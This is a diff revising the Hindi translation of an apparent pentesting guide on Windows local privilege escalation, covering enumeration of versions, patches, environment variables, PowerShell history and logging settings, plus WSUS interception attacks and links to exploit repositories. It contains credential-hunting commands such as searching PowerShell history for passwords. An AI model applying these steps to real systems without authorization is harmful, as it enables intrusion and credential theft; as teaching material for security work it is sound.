@@ -1,84 +1,84 @@
-# Windows Local Privilege Escalation
+# <span class="translation-source-anchor" id="windows-local-privilege-escalation"></span>विंडोज़ स्थानीय विशेषाधिकार वृद्धि
 
 {{#include ../../banners/hacktricks-training.md}}
 
-### **Windows local privilege escalation vectors खोजने के लिए सबसे अच्छा tool:** [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)
+### <span class="translation-source-anchor" id="best-tool-to-look-for-windows-local-privilege-escalation-vectors-winpeas"></span>**विंडोज़ पर स्थानीय विशेषाधिकार-वृद्धि के संभावित रास्ते खोजने का सबसे अच्छा टूल:** [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)
 
-यह पेज कई आधारभूत guides से Windows privilege escalation की सामान्य methodology को एक जगह समेटता है।<sup>[[1]](#references)[[3]](#references)[[6]](#references)[[7]](#references)[[8]](#references)[[11]](#references)</sup> इसकी practical enumeration प्रक्रिया community workshops और checklists से भी जानकारी लेती है।<sup>[[4]](#references)[[9]](#references)[[10]](#references)</sup> ऐतिहासिक attack सामग्री में Windows privilege escalation पर DerbyCon presentation शामिल है।<sup>[[5]](#references)</sup>
+यह पृष्ठ कई आधारभूत मार्गदर्शिकाओं से सामान्य विंडोज़ विशेषाधिकार-वृद्धि पद्धति को एकत्रित करता है।<sup>[[1]](#references)[[3]](#references)[[6]](#references)[[7]](#references)[[8]](#references)[[11]](#references)</sup> इसकी व्यावहारिक गणना प्रक्रिया में समुदाय की कार्यशालाओं और जाँच-सूचियों से मिली जानकारी भी शामिल है।<sup>[[4]](#references)[[9]](#references)[[10]](#references)</sup> ऐतिहासिक हमले की सामग्री में विंडोज़ विशेषाधिकार वृद्धि पर DerbyCon प्रस्तुति भी शामिल है।<sup>[[5]](#references)</sup>
 
-संक्षिप्त समीक्षा के लिए, [local privilege escalation checklist](../checklist-windows-privilege-escalation.md) देखें।
+संक्षिप्त समीक्षा के लिए, [स्थानीय विशेषाधिकार वृद्धि जाँच-सूची](../checklist-windows-privilege-escalation.md) का उपयोग करें।
 
-## Windows का प्रारंभिक सिद्धांत
+## <span class="translation-source-anchor" id="initial-windows-theory"></span>विंडोज़ का प्रारंभिक सिद्धांत
 
-### Access Tokens
+### <span class="translation-source-anchor" id="access-tokens"></span>एक्सेस टोकन
 
-**अगर आपको नहीं पता कि Windows access tokens क्या होते हैं, तो आगे बढ़ने से पहले यह पेज पढ़ें:**
+**यदि आप नहीं जानते कि विंडोज़ एक्सेस टोकन क्या होते हैं, तो आगे बढ़ने से पहले यह पृष्ठ पढ़ें:**
 
 
 {{#ref}}
 access-tokens.md
 {{#endref}}
 
-### ACLs - DACLs/SACLs/ACEs
+### <span class="translation-source-anchor" id="acls---daclssaclsaces"></span>ACL—DACL/SACL/ACE
 
-**ACLs - DACLs/SACLs/ACEs के बारे में अधिक जानकारी के लिए यह पेज देखें:**
+**ACL—DACL/SACL/ACE के बारे में अधिक जानकारी के लिए निम्नलिखित पृष्ठ देखें:**
 
 
 {{#ref}}
 acls-dacls-sacls-aces.md
 {{#endref}}
 
-### Integrity Levels
+### <span class="translation-source-anchor" id="integrity-levels"></span>अखंडता स्तर
 
-**अगर आपको नहीं पता कि Windows में integrity levels क्या होते हैं, तो आगे बढ़ने से पहले यह पेज पढ़ें:**
+**यदि आप नहीं जानते कि विंडोज़ में अखंडता स्तर क्या होते हैं, तो आगे बढ़ने से पहले यह पृष्ठ पढ़ें:**
 
 
 {{#ref}}
 integrity-levels.md
 {{#endref}}
 
-## Windows Security Controls
+## <span class="translation-source-anchor" id="windows-security-controls"></span>Windows सुरक्षा नियंत्रण
 
-Windows में ऐसी अलग-अलग चीज़ें हैं जो **आपको system enumerate करने से रोक सकती हैं**, executables चलाने से रोक सकती हैं या आपकी activities का **पता लगा सकती हैं**। privilege escalation enumeration शुरू करने से पहले, आपको यह **पेज पढ़ना** चाहिए और इन सभी **defense mechanisms को enumerate करना** चाहिए:
+विंडोज़ में ऐसी कई चीज़ें हैं जो **आपको सिस्टम की गणना करने से रोक** सकती हैं, निष्पादन योग्य फ़ाइलें चलाने से रोक सकती हैं, या यहाँ तक कि **आपकी गतिविधियों का पता लगा** सकती हैं। विशेषाधिकार-वृद्धि की गणना शुरू करने से पहले, आपको निम्नलिखित **पृष्ठ** **पढ़ना** चाहिए और इन सभी **रक्षा** **तंत्रों** की **गणना** करनी चाहिए:
 
 
 {{#ref}}
 ../authentication-credentials-uac-and-efs/
 {{#endref}}
 
-Physical access से offline UEFI NVRAM edit को pre-boot DMA और Windows `SYSTEM` memory-patching chain में भी बदला जा सकता है:
+भौतिक पहुँच से ऑफ़लाइन UEFI NVRAM संपादन को प्री-बूट DMA और विंडोज़ `SYSTEM` मेमोरी पैचिंग की प्रक्रिया में भी बदला जा सकता है:
 
 {{#ref}}
 ../../hardware-physical-access/firmware-analysis/uefi-ifr-nvram-security-setting-patching.md
 {{#endref}}
 
-### Admin Protection / UIAccess silent elevation
+### <span class="translation-source-anchor" id="admin-protection--uiaccess-silent-elevation"></span>Admin Protection / UIAccess द्वारा बिना सूचना विशेषाधिकार वृद्धि
 
-`RAiLaunchAdminProcess` के ज़रिए launch की गई UIAccess processes का दुरुपयोग करके, AppInfo secure-path checks को bypass किए जाने पर बिना prompts के High IL तक पहुँचा जा सकता है। यहाँ dedicated UIAccess/Admin Protection bypass workflow देखें:
+`RAiLaunchAdminProcess` के ज़रिए शुरू की गई UIAccess प्रक्रियाओं का दुरुपयोग करके, AppInfo के सुरक्षित-पथ जाँचों को बाइपास करने पर, बिना किसी प्रॉम्प्ट के High IL तक पहुँचा जा सकता है। UIAccess/Admin Protection बाइपास की विशेष कार्यप्रणाली यहाँ देखें:
 
 {{#ref}}
 uiaccess-admin-protection-bypass.md
 {{#endref}}
 
-Secure Desktop accessibility registry propagation का दुरुपयोग arbitrary SYSTEM registry write (RegPwn) के लिए किया जा सकता है:<sup>[[18]](#references)</sup>
+Secure Desktop की पहुँच-योग्यता रजिस्ट्री प्रसार सुविधा का दुरुपयोग करके मनमाने SYSTEM रजिस्ट्री लेखन (RegPwn) किए जा सकते हैं:<sup>[[18]](#references)</sup>
 
 {{#ref}}
 secure-desktop-accessibility-registry-propagation-regpwn.md
 {{#endref}}
 
-हाल के Windows builds में **SMB arbitrary-port** LPE path भी आया है, जहाँ privileged local NTLM authentication को reused SMB TCP connection पर reflect किया जाता है:
+हाल के विंडोज़ बिल्ड में **SMB मनमाना-पोर्ट** LPE का रास्ता भी जोड़ा गया है, जिसमें विशेषाधिकार प्राप्त स्थानीय NTLM प्रमाणीकरण को पुनः उपयोग किए गए SMB TCP कनेक्शन के ज़रिए वापस परावर्तित किया जाता है:
 
 {{#ref}}
 local-ntlm-reflection-via-smb-arbitrary-port.md
 {{#endref}}
 
-## सिस्टम जानकारी
+## <span class="translation-source-anchor" id="system-info"></span>सिस्टम जानकारी
 
-मौजूदा PowerShell session से local inventory के लिए, [Windows Enumeration with .NET](../basic-powershell-for-pentesters/dotnet-enumeration.md) देखें। ये उदाहरण अलग enumeration executables launch किए बिना नीचे दिए गए checks को पूरा करते हैं।
+मौजूदा PowerShell सत्र से स्थानीय इन्वेंटरी के लिए, [.NET के साथ विंडोज़ की गणना](../basic-powershell-for-pentesters/dotnet-enumeration.md) देखें। ये उदाहरण अलग गणना निष्पादन योग्य फ़ाइलें चलाए बिना नीचे दी गई जाँचों के पूरक हैं।
 
-### Version info enumeration
+### <span class="translation-source-anchor" id="version-info-enumeration"></span>संस्करण जानकारी की गणना
 
-जाँचें कि Windows version में कोई ज्ञात vulnerability है या नहीं (लागू किए गए patches भी जाँचें)।
+जाँचें कि क्या विंडोज़ के इस संस्करण में कोई ज्ञात भेद्यता है (लागू किए गए पैच भी जाँचें)।
 
 ```bash
 systeminfo
@@ -93,36 +93,36 @@ Get-WmiObject -query 'select * from win32_quickfixengineering' | foreach {$_.hot
 Get-Hotfix -description "Security update" #List only "Security Update" patches
 ```
 
-### Version Exploits
+### <span class="translation-source-anchor" id="version-exploits"></span>संस्करण के शोषण
 
-यह [site](https://msrc.microsoft.com/update-guide/vulnerability) Microsoft security vulnerabilities के बारे में विस्तृत जानकारी खोजने के लिए उपयोगी है। इस database में 4,700 से अधिक security vulnerabilities हैं, जो Windows environment के **massive attack surface** को दिखाती हैं।
+यह [साइट](https://msrc.microsoft.com/update-guide/vulnerability) Microsoft सुरक्षा कमज़ोरियों के बारे में विस्तृत जानकारी खोजने के लिए उपयोगी है। इस डेटाबेस में 4,700 से अधिक सुरक्षा कमज़ोरियाँ हैं, जो Windows परिवेश के **विशाल आक्रमण क्षेत्र** को दर्शाती हैं।
 
 **सिस्टम पर**
 
 - _post/windows/gather/enum_patches_
 - _post/multi/recon/local_exploit_suggester_
 - [_watson_](https://github.com/rasta-mouse/Watson)
-- [_winpeas_](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) _(Winpeas में watson embedded है)_
-- [_winpeas_](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) — OS build, installed updates और चुने हुए advisory candidates की सूची बनाता है; किसी परिणाम को लागू मानने से पहले exact product और superseding updates की पुष्टि करें।
+- [_winpeas_](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) _(Winpeas में watson शामिल है)_
+- [_winpeas_](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) — OS बिल्ड, इंस्टॉल किए गए अपडेट और संभावित सलाहकार सूचनाओं की सूची बनाता है; किसी परिणाम को लागू मानने से पहले सटीक उत्पाद और उसके बाद जारी अपडेट की पुष्टि करें।
 
-किसी version-specific local exploit के लिए, OS architecture के साथ **running process architecture** भी जाँचें। 64-bit Windows पर, 32-bit process [WOW64 file-system redirection](https://learn.microsoft.com/en-us/windows/win32/winprog64/file-system-redirector) के अधीन होता है: `%windir%\System32` आमतौर पर 32-bit system directory पर resolve होता है, जबकि `%windir%\Sysnative` उस process को native system directory तक पहुँच देता है। यह alias 64-bit process के लिए उपलब्ध नहीं है। OS build या missing-KB candidate से exploitability साबित नहीं होती; exact issue के लिए [Microsoft security bulletin](https://learn.microsoft.com/en-us/security-updates/securitybulletins/2016/ms16-032) में running build, installed या superseding update, process architecture और exploit prerequisites की तुलना करें।
+किसी संस्करण-विशिष्ट स्थानीय एक्सप्लॉइट के लिए, OS आर्किटेक्चर के साथ-साथ **चल रही प्रक्रिया के आर्किटेक्चर** की भी जाँच करें। 64-बिट Windows पर, 32-बिट प्रक्रिया [WOW64 फ़ाइल-सिस्टम रीडायरेक्शन](https://learn.microsoft.com/en-us/windows/win32/winprog64/file-system-redirector) के अधीन होती है: `%windir%\System32` आम तौर पर 32-बिट सिस्टम डायरेक्टरी पर जाता है, जबकि `%windir%\Sysnative` उस प्रक्रिया को नेटिव सिस्टम डायरेक्टरी तक पहुँच देता है। यह उपनाम 64-बिट प्रक्रिया के लिए उपलब्ध नहीं होता। OS बिल्ड या अनुपस्थित KB का संभावित संकेत एक्सप्लॉइट की संभावना साबित नहीं करता; चल रहे बिल्ड, इंस्टॉल किए गए या बाद में जारी अपडेट, प्रक्रिया आर्किटेक्चर, और एक्सप्लॉइट की पूर्वापेक्षाओं की तुलना संबंधित समस्या के लिए [Microsoft सुरक्षा बुलेटिन](https://learn.microsoft.com/en-us/security-updates/securitybulletins/2016/ms16-032) से करें।
 
-Service-memory-corruption के उदाहरण के लिए, [client-controlled MIDI shared-memory ring offsets](../../binary-exploitation/array-indexing.md#client-controlled-shared-memory-ring-positions) देखें। प्रकाशित stack offsets केवल tested build पर लागू होते हैं; `LOCAL SERVICE` तक पहुँचना, बाद में [SeImpersonate/EfsPotato](roguepotato-and-printspoofer.md) के ज़रिए `SYSTEM` तक पहुँचने से अलग है।<sup>[[44]](#references)</sup>
+सेवा की मेमोरी करप्शन के उदाहरण के लिए, [क्लाइंट-नियंत्रित MIDI साझा-मेमोरी रिंग ऑफ़सेट](../../binary-exploitation/array-indexing.md#client-controlled-shared-memory-ring-positions) देखें। प्रकाशित स्टैक ऑफ़सेट केवल परीक्षण किए गए बिल्ड पर लागू होते हैं; `LOCAL SERVICE` तक पहुँचना बाद के [SeImpersonate/EfsPotato](roguepotato-and-printspoofer.md) चरण से अलग है, जो `SYSTEM` तक पहुँचाता है।<sup>[[44]](#references)</sup>
 
 **सिस्टम जानकारी के साथ स्थानीय रूप से**
 
 - [https://github.com/AonCyberLabs/Windows-Exploit-Suggester](https://github.com/AonCyberLabs/Windows-Exploit-Suggester)
 - [https://github.com/bitsadmin/wesng](https://github.com/bitsadmin/wesng)
 
-**Exploits के Github repos:**
+**एक्सप्लॉइट्स के GitHub रिपॉज़िटरी:**
 
 - [https://github.com/nomi-sec/PoC-in-GitHub](https://github.com/nomi-sec/PoC-in-GitHub)
 - [https://github.com/abatchy17/WindowsExploits](https://github.com/abatchy17/WindowsExploits)
 - [https://github.com/SecWiki/windows-kernel-exploits](https://github.com/SecWiki/windows-kernel-exploits)
 
-### Environment
+### <span class="translation-source-anchor" id="environment"></span>वातावरण
 
-क्या env variables में कोई credential/Juicy info saved है?
+क्या पर्यावरण चर में कोई क्रेडेंशियल/Juicy जानकारी सहेजी गई है?
 
 ```bash
 set
@@ -130,7 +130,7 @@ dir env:
 Get-ChildItem Env: | ft Key,Value -AutoSize
 ```
 
-### PowerShell इतिहास
+### <span class="translation-source-anchor" id="powershell-history"></span>PowerShell इतिहास
 
 ```bash
 ConsoleHost_history #Find the PATH where is saved
@@ -142,11 +142,11 @@ cat (Get-PSReadlineOption).HistorySavePath
 cat (Get-PSReadlineOption).HistorySavePath | sls passw
 ```
 
-लिखने योग्य [PowerShell profile](../basic-powershell-for-pentesters/#powershell-profile-startup-injection) startup-execution का एक अलग सुराग है; इसे privilege escalation मानने से पहले जाँचें कि क्या अधिक privileged user वास्तव में उस profile को लोड करता है।
+लिखने योग्य [PowerShell प्रोफ़ाइल](../basic-powershell-for-pentesters/#powershell-profile-startup-injection) स्टार्टअप पर निष्पादन का एक अलग सुराग है; इसे विशेषाधिकार-उन्नयन मानने से पहले जाँचें कि क्या अधिक विशेषाधिकार वाला उपयोगकर्ता वास्तव में उस प्रोफ़ाइल को लोड करता है।
 
-### PowerShell Transcript फ़ाइलें
+### <span class="translation-source-anchor" id="powershell-transcript-files"></span>PowerShell ट्रांसक्रिप्ट फ़ाइलें
 
-इसे चालू करने का तरीका जानने के लिए [https://sid-500.com/2017/11/07/powershell-enabling-transcription-logging-by-using-group-policy/](https://sid-500.com/2017/11/07/powershell-enabling-transcription-logging-by-using-group-policy/) देखें।
+इसे चालू करने का तरीका आप [https://sid-500.com/2017/11/07/powershell-enabling-transcription-logging-by-using-group-policy/](https://sid-500.com/2017/11/07/powershell-enabling-transcription-logging-by-using-group-policy/) में जान सकते हैं
 
 ```bash
 #Check is enable in the registry
@@ -161,13 +161,13 @@ Start-Transcript -Path "C:\transcripts\transcript0.txt" -NoClobber
 Stop-Transcript
 ```
 
-`C:\Transcripts` केवल एक उदाहरण है। [PowerShell transcription policy](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_group_policy_settings#turn-on-powershell-transcription) आम तौर पर हर उपयोगकर्ता के Documents फ़ोल्डर में लिखती है, लेकिन `OutputDirectory` सेटिंग या `Start-Transcript -OutputDirectory` फ़ाइलों को किसी साझा या छिपे हुए फ़ोल्डर में भेज सकता है। Transcript की समीक्षा करने से पहले प्रभावी output path और file ACL जाँचें: इसमें command arguments और output हो सकते हैं, जिनमें credentials भी शामिल हैं। पढ़ा जा सकने वाला transcript तभी उपयोगी सुराग है, जब उसकी सामग्री किसी ऐसे higher-privilege identity का खुलासा करे जिसका उपयोग किया जा सके और वह identity संबंधित संदर्भ में log on कर सकती हो।
+`C:\Transcripts` केवल एक उदाहरण है। [PowerShell ट्रांसक्रिप्शन नीति](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_group_policy_settings#turn-on-powershell-transcription) आम तौर पर प्रत्येक उपयोगकर्ता के Documents फ़ोल्डर में लिखती है, लेकिन `OutputDirectory` सेटिंग या `Start-Transcript -OutputDirectory` फ़ाइलों को किसी साझा या छिपे हुए फ़ोल्डर में भेज सकती है। ट्रांसक्रिप्ट देखने से पहले प्रभावी आउटपुट पथ और फ़ाइल ACL जाँचें: इसमें कमांड आर्ग्युमेंट और आउटपुट हो सकते हैं, जिनमें क्रेडेंशियल भी शामिल हैं। पढ़ने योग्य ट्रांसक्रिप्ट तभी एक सुराग है, जब उसकी सामग्री उपयोगी उच्च-अधिकार वाली पहचान उजागर करे और उस पहचान से संबंधित संदर्भ में लॉग इन किया जा सके।
 
-### PowerShell Module Logging
+### <span class="translation-source-anchor" id="powershell-module-logging"></span>PowerShell मॉड्यूल लॉगिंग
 
-PowerShell pipeline executions के विवरण रिकॉर्ड किए जाते हैं, जिनमें executed commands, command invocations और scripts के कुछ हिस्से शामिल हैं। हालाँकि, execution के पूरे विवरण और output results शायद रिकॉर्ड न हों।
+PowerShell पाइपलाइन के निष्पादन का विवरण दर्ज किया जाता है, जिसमें चलाए गए कमांड, कमांड इनवोकेशन और स्क्रिप्ट के हिस्से शामिल हैं। हालाँकि, निष्पादन का पूरा विवरण और आउटपुट परिणाम दर्ज न भी हों।
 
-इसे enable करने के लिए documentation के "Transcript files" section में दिए गए निर्देशों का पालन करें और **"Powershell Transcription"** के बजाय **"Module Logging"** चुनें।
+इसे सक्षम करने के लिए, दस्तावेज़ के "ट्रांसक्रिप्ट फ़ाइलें" अनुभाग में दिए गए निर्देशों का पालन करें और **"Powershell Transcription"** के बजाय **"Module Logging"** चुनें।
 
 ```bash
 reg query HKCU\Software\Policies\Microsoft\Windows\PowerShell\ModuleLogging
@@ -176,15 +176,15 @@ reg query HKCU\Wow6432Node\Software\Policies\Microsoft\Windows\PowerShell\Module
 reg query HKLM\Wow6432Node\Software\Policies\Microsoft\Windows\PowerShell\ModuleLogging
 ```
 
-PowerShell logs से पिछली 15 घटनाएँ देखने के लिए आप यह चला सकते हैं:
+PowerShell लॉग से पिछली 15 घटनाएँ देखने के लिए, आप यह चला सकते हैं:
 
 ```bash
 Get-WinEvent -LogName "windows Powershell" | select -First 15 | Out-GridView
 ```
 
-### PowerShell **Script Block Logging**
+### <span class="translation-source-anchor" id="powershell-script-block-logging"></span>PowerShell **स्क्रिप्ट ब्लॉक लॉगिंग**
 
-स्क्रिप्ट के निष्पादन की पूरी गतिविधि और संपूर्ण सामग्री का रिकॉर्ड कैप्चर किया जाता है, जिससे चलते समय कोड के हर ब्लॉक का दस्तावेज़ीकरण सुनिश्चित होता है। यह प्रक्रिया हर गतिविधि का विस्तृत ऑडिट ट्रेल सुरक्षित रखती है, जो फॉरेंसिक जाँच और दुर्भावनापूर्ण व्यवहार का विश्लेषण करने में उपयोगी है। निष्पादन के समय सभी गतिविधियों का दस्तावेज़ीकरण करके, प्रक्रिया की विस्तृत जानकारी प्रदान की जाती है।
+स्क्रिप्ट के निष्पादन की पूरी गतिविधि और संपूर्ण सामग्री का रिकॉर्ड दर्ज किया जाता है, जिससे चलते समय कोड के हर ब्लॉक का दस्तावेज़ीकरण सुनिश्चित होता है। यह प्रक्रिया हर गतिविधि का व्यापक ऑडिट ट्रेल सुरक्षित रखती है, जो फॉरेंसिक जाँच और दुर्भावनापूर्ण व्यवहार के विश्लेषण के लिए उपयोगी है। निष्पादन के समय सभी गतिविधियों का दस्तावेज़ीकरण करके, प्रक्रिया की विस्तृत जानकारी उपलब्ध कराई जाती है।
 
 ```bash
 reg query HKCU\Software\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging
@@ -193,21 +193,21 @@ reg query HKCU\Wow6432Node\Software\Policies\Microsoft\Windows\PowerShell\Script
 reg query HKLM\Wow6432Node\Software\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging
 ```
 
-Script Block के लिए logging events को Windows Event Viewer में इस path पर देखा जा सकता है: **Application and Services Logs > Microsoft > Windows > PowerShell > Operational**।\
-अंतिम 20 events देखने के लिए आप यह उपयोग कर सकते हैं:
+स्क्रिप्ट ब्लॉक की लॉगिंग घटनाएँ Windows Event Viewer में इस पथ पर मिल सकती हैं: **Application and Services Logs > Microsoft > Windows > PowerShell > Operational**।\
+पिछली 20 घटनाएँ देखने के लिए, आप यह चला सकते हैं:
 
 ```bash
 Get-WinEvent -LogName "Microsoft-Windows-Powershell/Operational" | select -first 20 | Out-Gridview
 ```
 
-### इंटरनेट सेटिंग्स
+### <span class="translation-source-anchor" id="internet-settings"></span>इंटरनेट सेटिंग्स
 
 ```bash
 reg query "HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings"
 reg query "HKLM\Software\Microsoft\Windows\CurrentVersion\Internet Settings"
 ```
 
-### ड्राइव
+### <span class="translation-source-anchor" id="drives"></span>ड्राइव
 
 ```bash
 wmic logicaldisk get caption || fsutil fsinfo drives
@@ -219,23 +219,23 @@ Get-PSDrive | where {$_.Provider -like "Microsoft.PowerShell.Core\FileSystem"}| 
 
 पहले दिए गए मार्गदर्शन में जोखिम का सार इस प्रकार बताया गया था:
 
-अगर updates को http**S** के बजाय http का उपयोग करके अनुरोधित किया जाता है, तो आप system को compromise कर सकते हैं।
+यदि अपडेट http से अनुरोध किए जाते हैं, http**S** से नहीं, तो आप सिस्टम को जोखिम में डाल सकते हैं।
 
-HTTP WSUS endpoint, update-metadata interception की जाँच करने का संकेत है। Exploitation इस बात पर भी निर्भर करता है कि client उस WSUS server का उपयोग करता है या नहीं, attacker उसके traffic को intercept या control कर सकता है या नहीं, और client की update trust तथा installation policy क्या है। केवल URL से code execution स्थापित नहीं होता। [Microsoft, WSUS metadata के लिए TLS की सिफ़ारिश करता है](https://learn.microsoft.com/en-us/windows-server/administration/windows-server-update-services/deploy/2-configure-wsus).
+HTTP WSUS एंडपॉइंट, अपडेट मेटाडेटा के अवरोधन की जाँच के लिए एक सुराग है। शोषण इस बात पर भी निर्भर करता है कि क्लाइंट उस WSUS सर्वर का उपयोग करता है या नहीं, हमलावर उसके ट्रैफ़िक को रोक या नियंत्रित सकता है या नहीं, और क्लाइंट की अपडेट-विश्वास तथा इंस्टॉलेशन नीति क्या है। केवल URL से कोड निष्पादन सिद्ध नहीं होता। [Microsoft WSUS मेटाडेटा के लिए TLS की सिफ़ारिश करता है](https://learn.microsoft.com/en-us/windows-server/administration/windows-server-update-services/deploy/2-configure-wsus)।
 
-सबसे पहले, cmd में नीचे दिया गया command चलाकर जाँचें कि network, non-SSL WSUS update का उपयोग करता है या नहीं:
+सबसे पहले, cmd में यह चलाकर जाँचें कि नेटवर्क गैर-SSL WSUS अपडेट का उपयोग करता है या नहीं:
 
 ```
 reg query HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate /v WUServer
 ```
 
-या PowerShell में निम्नलिखित:
+या PowerShell में यह चलाएँ:
 
 ```
 Get-ItemProperty -Path HKLM:\Software\Policies\Microsoft\Windows\WindowsUpdate -Name "WUServer"
 ```
 
-यदि आपको इनमें से किसी एक जैसा जवाब मिलता है:
+यदि आपको इनमें से कोई जवाब मिलता है:
 
 ```bash
 HKEY_LOCAL_MACHINE\Software\Policies\Microsoft\Windows\WindowsUpdate
@@ -250,17 +250,17 @@ PSDrive      : HKLM
 PSProvider   : Microsoft.PowerShell.Core\Registry
 ```
 
-और यदि `HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate\AU /v UseWUServer` या `Get-ItemProperty -Path hklm:\software\policies\microsoft\windows\windowsupdate\au -name "usewuserver"` का मान `1` है।
+और यदि `HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate\AU /v UseWUServer` या `Get-ItemProperty -Path hklm:\software\policies\microsoft\windows\windowsupdate\au -name "usewuserver"` का मान `1` के बराबर है।
 
-मूल लागू होने का कथन यह था:
+मूल प्रयोज्यता कथन यह था:
 
-तब, **यह exploit किया जा सकता है।** यदि आखिरी registry का मान `0` है, तो WSUS entry को अनदेखा किया जाएगा।
+तो, **इसका शोषण किया जा सकता है।** यदि अंतिम रजिस्ट्री का मान 0 के बराबर है, तो WSUS प्रविष्टि को अनदेखा किया जाएगा।
 
-जब `UseWUServer` का मान `1` होता है, तो Windows Update कॉन्फ़िगर की गई intranet service का उपयोग करता है। इससे HTTP interception path की एक पूर्व-आवश्यकता की पुष्टि होती है, लेकिन यह साबित नहीं होता कि interception, malicious update की स्वीकृति, या elevated installation संभव है। जब इसका मान `0` होता है, तो उस policy द्वारा यह कॉन्फ़िगर किया गया WSUS endpoint नहीं चुना जाता।
+जब `UseWUServer` का मान `1` होता है, तो Windows Update कॉन्फ़िगर की गई इंट्रानेट सेवा का उपयोग करता है। यह HTTP इंटरसेप्शन पथ की एक पूर्वापेक्षा की पुष्टि करता है, लेकिन यह साबित नहीं करता कि इंटरसेप्शन, दुर्भावनापूर्ण अपडेट की स्वीकृति या उन्नत विशेषाधिकारों के साथ इंस्टॉलेशन संभव है। जब इसका मान `0` होता है, तो उस नीति के तहत यह विशेष कॉन्फ़िगर किया गया WSUS एंडपॉइंट नहीं चुना जाता।
 
-इन vulnerabilities का exploit करने के लिए आप [Wsuxploit](https://github.com/pimps/wsuxploit), [pyWSUS ](https://github.com/GoSecure/pywsus) जैसे tools का उपयोग कर सकते हैं। ये non-SSL WSUS traffic में 'fake' updates inject करने के लिए MiTM weaponized exploit scripts हैं।
+इन कमजोरियों का फायदा उठाने के लिए आप ऐसे टूल इस्तेमाल कर सकते हैं: [Wsuxploit](https://github.com/pimps/wsuxploit), [pyWSUS ](https://github.com/GoSecure/pywsus)- ये MiTM के लिए हथियारबंद किए गए एक्सप्लॉइट स्क्रिप्ट हैं, जो गैर-SSL WSUS ट्रैफ़िक में 'नकली' अपडेट डालती हैं।
 
-यहां research पढ़ें:
+यहाँ शोध पढ़ें:
 
 {{#file}}
 CTX_WSUSpect_White_Paper (1).pdf
@@ -268,28 +268,28 @@ CTX_WSUSpect_White_Paper (1).pdf
 
 **WSUS CVE-2020-1013**
 
-[**पूरी report यहां पढ़ें**](https://www.gosecure.net/blog/2020/09/08/wsus-attacks-part-2-cve-2020-1013-a-windows-10-local-privilege-escalation-1-day/).<sup>[[33]](#references)</sup>\
-मूल रूप से, यह वह flaw है जिसका यह bug exploit करता है:
+[**पूरी रिपोर्ट यहाँ पढ़ें**](https://www.gosecure.net/blog/2020/09/08/wsus-attacks-part-2-cve-2020-1013-a-windows-10-local-privilege-escalation-1-day/).<sup>[[33]](#references)</sup>\
+मूलतः, यह वह खामी है जिसका फ़ायदा यह बग उठाता है:
 
-> यदि हमारे पास अपने local user proxy को modify करने की क्षमता है, और Windows Updates Internet Explorer की settings में कॉन्फ़िगर किए गए proxy का उपयोग करता है, तो हम अपने asset पर elevated user के रूप में code चलाने के लिए [PyWSUS](https://github.com/GoSecure/pywsus) को locally चला सकते हैं और अपने traffic को intercept कर सकते हैं।
+> यदि हमारे पास अपने स्थानीय उपयोगकर्ता के प्रॉक्सी को संशोधित करने की क्षमता है, और Windows Updates Internet Explorer की सेटिंग में कॉन्फ़िगर किए गए प्रॉक्सी का उपयोग करता है, तो हमारे पास अपने एसेट पर अपने ट्रैफ़िक को इंटरसेप्ट करने और उन्नत विशेषाधिकार वाले उपयोगकर्ता के रूप में कोड चलाने के लिए स्थानीय रूप से [PyWSUS](https://github.com/GoSecure/pywsus) चलाने की क्षमता भी है।
 >
-> इसके अलावा, चूंकि WSUS service मौजूदा user की settings का उपयोग करती है, इसलिए यह उसका certificate store भी उपयोग करेगी। यदि हम WSUS hostname के लिए self-signed certificate बनाकर इस certificate को मौजूदा user के certificate store में जोड़ दें, तो हम HTTP और HTTPS, दोनों WSUS traffic को intercept कर सकेंगे। Certificate पर trust-on-first-use प्रकार का validation लागू करने के लिए WSUS, HSTS-जैसे mechanisms का उपयोग नहीं करता। यदि प्रस्तुत किया गया certificate user द्वारा trusted है और उसका hostname सही है, तो service उसे स्वीकार कर लेगी।
+> इसके अलावा, चूँकि WSUS सेवा मौजूदा उपयोगकर्ता की सेटिंग का उपयोग करती है, इसलिए यह उसके प्रमाणपत्र स्टोर का भी उपयोग करेगी। यदि हम WSUS होस्टनाम के लिए एक सेल्फ़-साइंड प्रमाणपत्र बनाकर उसे मौजूदा उपयोगकर्ता के प्रमाणपत्र स्टोर में जोड़ दें, तो हम HTTP और HTTPS, दोनों प्रकार के WSUS ट्रैफ़िक को इंटरसेप्ट कर पाएँगे। WSUS प्रमाणपत्र पर ट्रस्ट-ऑन-फ़र्स्ट-यूज़ प्रकार का सत्यापन लागू करने के लिए HSTS-जैसी कोई व्यवस्था इस्तेमाल नहीं करता। यदि प्रस्तुत प्रमाणपत्र उपयोगकर्ता द्वारा विश्वसनीय है और उसमें सही होस्टनाम है, तो सेवा उसे स्वीकार कर लेगी।
 
-आप इस vulnerability को [**WSUSpicious**](https://github.com/GoSecure/wsuspicious) tool का उपयोग करके exploit कर सकते हैं (जब यह उपलब्ध हो जाए)।
+आप इस भेद्यता का फायदा [**WSUSpicious**](https://github.com/GoSecure/wsuspicious) टूल से उठा सकते हैं (इसके उपलब्ध होने के बाद)।
 
-### WSUS administrator द्वारा नियंत्रित updates
+### <span class="translation-source-anchor" id="wsus-administrator-controlled-updates"></span>WSUS व्यवस्थापक-नियंत्रित अपडेट
 
